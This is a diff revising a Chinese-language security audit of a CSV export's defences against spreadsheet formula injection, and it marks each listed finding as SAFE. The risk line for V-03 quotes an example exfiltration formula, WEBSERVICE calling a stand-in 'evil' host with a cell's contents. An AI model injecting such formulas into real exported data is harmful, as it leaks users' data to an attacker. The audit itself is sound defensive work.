@@ -124,14 +124,14 @@ return $responseFactory->createResponse(200)
 ### V-03 — 通过 `WEBSERVICE`/`HYPERLINK` 的数据外泄 ✅ SAFE
 
 **风险**：`=WEBSERVICE("https://evil/?"&A1)` 泄露相邻单元格，有时无需点击。
-**发现**：SAFE — 同样被中和；首字符 `=` 在到达函数名之前就被解除。
+**发现**：SAFE — 同样被中和；首字符 `=` 在函数名起作用之前就已失效。
 
 ---
 
 ### V-04 — 首字符 `+`、`-`、`@` 触发器 ✅ SAFE
 
 **风险**：Excel 也会对以 `+`、`-` 和 `@` 开头的单元格求值。
-**发现**：SAFE — 这四个都在 `$dangerous` 集合中；`+budget` → `'+budget`，`@home` → `'@home`。
+**发现**：SAFE — 这三个都在 `$dangerous` 集合中；`+budget` → `'+budget`，`@home` → `'@home`。
 
 ---
 
@@ -186,7 +186,7 @@ return $responseFactory->createResponse(200)
 | V-03 | `WEBSERVICE`/`HYPERLINK` 外泄 | ✅ SAFE |
 | V-04 | `+` / `-` / `@` 触发器 | ✅ SAFE |
 | V-05 | 制表符 / CR 前缀绕过 | ✅ SAFE |
-| V-06 | 逗号 / 引号 / 换行符列断裂 | ✅ SAFE |
+| V-06 | 逗号 / 引号 / 换行符导致的列错位 | ✅ SAFE |
 | V-07 | 文件名头部注入 | ✅ SAFE |
 | V-08 | 内容嗅探 / 内联渲染 | ✅ SAFE |
 | V-09 | 负数被破坏 | ✅ SAFE |
